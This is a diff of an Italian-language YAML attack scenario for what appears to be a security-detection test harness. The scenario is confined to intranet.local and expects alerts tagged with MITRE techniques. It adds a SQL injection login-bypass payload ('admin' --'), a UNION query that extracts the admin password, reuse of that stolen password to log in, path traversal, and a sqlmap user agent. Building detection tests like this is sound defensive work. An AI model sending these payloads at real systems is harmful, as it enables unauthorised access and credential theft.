@@ -1,24 +1,31 @@
 scenario_id: a-web
-description: Attacco al pannello web con SQL injection e path traversal
+description: Attacco al pannello web con SQL injection nel login e nella ricerca, poi path traversal
 allowed_targets:
   - intranet.local:80
 
-vars:
-  web_user: l.caputo
-  web_password: Primavera26
+# RF21: si presenta come un noto strumento di attacco; il valore deve comparire negli eventi.
+client:
+  user_agent: sqlmap/1.8.11#stable (https://sqlmap.org)
+
+# RF29: nelle varianti questi due step si scambiano (entrambi partono da una sessione già aperta).
+interchangeable_steps:
+  - [login-con-password-rubata, path-traversal]
 
 steps:
-  - id: login-debole
+  # 1. SQL injection nel login (RF27): "--" commenta il controllo della password. Si entra come admin
+  #    senza conoscerla. Il login riuscito risponde 302, uno fallito resta 200.
+  - id: login-con-sql-injection
     type: http
     target: intranet.local:80
     method: POST
     path: /login
     form:
-      username: ${web_user}
-      password: ${web_password}
+      username: "admin' --"
+      password: qualsiasi
     expected_status: 302
     timeout_seconds: 15
 
+  # 2. SQL injection nella ricerca: la UNION aggiunge ai risultati gli utenti del pannello.
   - id: sql-injection
     type: http
     target: intranet.local:80
@@ -31,6 +38,19 @@ steps:
     extract:
       admin_pw: "<td>admin</td>\\s*<td>([^<]+)</td>"
 
+  # 3. Login vero con la password rubata al passo 2 (RF28).
+  - id: login-con-password-rubata
+    type: http
+    target: intranet.local:80
+    method: POST
+    path: /login
+    form:
+      username: admin
+      password: ${admin_pw}
+    expected_status: 302
+    timeout_seconds: 15
+
+  # 4. Path traversal nel download.
   - id: path-traversal
     type: http
     target: intranet.local:80
@@ -45,9 +65,9 @@ steps:
 
 expected:
   alerts:
-    - technique: T1078
+    - technique: T1078      # Valid Accounts: login con la password rubata
       trap: web
-    - technique: T1190
+    - technique: T1190      # Exploit Public-Facing Application: SQL injection nel login e nella ricerca
       trap: web
-    - technique: T1083
+    - technique: T1083      # File and Directory Discovery: path traversal
       trap: web
